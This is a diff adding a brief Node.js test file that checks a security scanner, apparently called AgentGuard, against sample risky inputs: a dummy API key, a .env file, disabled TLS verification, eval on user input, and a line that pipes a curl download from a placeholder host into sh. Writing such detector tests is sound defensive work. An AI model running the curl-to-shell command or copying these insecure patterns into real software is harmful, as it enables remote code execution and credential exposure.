@@ -1,0 +1,10 @@
+const assert=require('node:assert/strict');
+const {inspect}=require('../docs/app.js');
+assert.deepEqual(inspect('main.py','print(42)'),[]);
+assert.equal(inspect('settings.env','API_KEY="sk-'+'DEMOonly123'.repeat(3)+'"')[0].rule,'AG101');
+assert.equal(inspect('.env','X=1')[0].rule,'AG104');
+assert.deepEqual(inspect('.env.example','X=1'),[]);
+assert.equal(inspect('client.py','client.get(url,\n    verify=False)')[0].line,2);
+assert.equal(inspect('app.js','ev'+'al(input)')[0].rule,'AG304');
+assert.equal(inspect('deploy.sh','curl https://example.invalid/setup '+'| sh')[0].rule,'AG201');
+console.log('AgentGuard browser rules passed');
